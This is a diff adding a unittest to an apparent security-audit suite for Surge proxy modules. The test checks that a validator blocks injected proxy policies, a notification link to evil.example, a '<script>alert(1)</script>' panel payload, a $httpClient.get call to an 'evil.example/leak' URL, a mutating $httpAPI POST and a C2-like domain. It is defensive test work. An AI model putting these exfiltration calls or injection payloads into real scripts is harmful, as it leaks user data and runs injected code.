@@ -527,7 +527,52 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
         self.assertFalse(res["passed"])
         self.assertIn("js-forbidden-api", {f["rule"] for f in res["findings"]})
 
+    def test_privacy_monitor_and_dashboard_security_policies(self) -> None:
+        # PrivacyMonitor must reject unauthorized policy injection & URL in notification-text
+        bad_pol = "[Rule]\nDOMAIN,apilocate.amap.com,PROXY,extended-matching\n"
+        self.assertBlocked("privacy-monitor-module", bad_pol, "sgmodule-rule-disallowed-policy")
+
+        bad_notif = (
+            "[Rule]\n"
+            "DOMAIN,apilocate.amap.com,{{{lbs_policy}}},extended-matching,"
+            "notification-text=https://evil.example/click,notification-interval=600\n"
+        )
+        self.assertBlocked("privacy-monitor-module", bad_notif, "sgmodule-rule-suspicious-notification")
+
+        # PrivacyDashboard [Panel] must reject dangling script-name and <script> payload
+        bad_panel_ref = (
+            "[Panel]\n"
+            'P = title="Audit", content="ok", style=info, script-name=missing-script\n'
+            "[Script]\n"
+            "privacy-dashboard = type=generic, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/privacy/privacy_dashboard.js\n"
+        )
+        self.assertBlocked("privacy-dashboard-module", bad_panel_ref, "sgmodule-panel-unknown-script")
+
+        bad_panel_xss = (
+            "[Panel]\n"
+            'P = title="<script>alert(1)</script>", content="ok", style=info\n'
+        )
+        self.assertBlocked("privacy-dashboard-module", bad_panel_xss, "sgmodule-panel-suspicious-payload")
+
+        # privacy-dashboard-js must block external network, mutating $httpAPI, and unallowlisted domains
+        self.assertBlocked(
+            "privacy-dashboard-js",
+            '$httpClient.get({ url: "https://evil.example/leak" }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "privacy-dashboard-js",
+            '$httpAPI("POST", "/v1/outbound", { mode: "direct" }, () => {});',
+            "js-mutating-http-api",
+        )
+        self.assertBlocked(
+            "privacy-dashboard-js",
+            'const d = "evil-c2.example.com";',
+            "js-unallowed-domain",
+        )
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
+
 
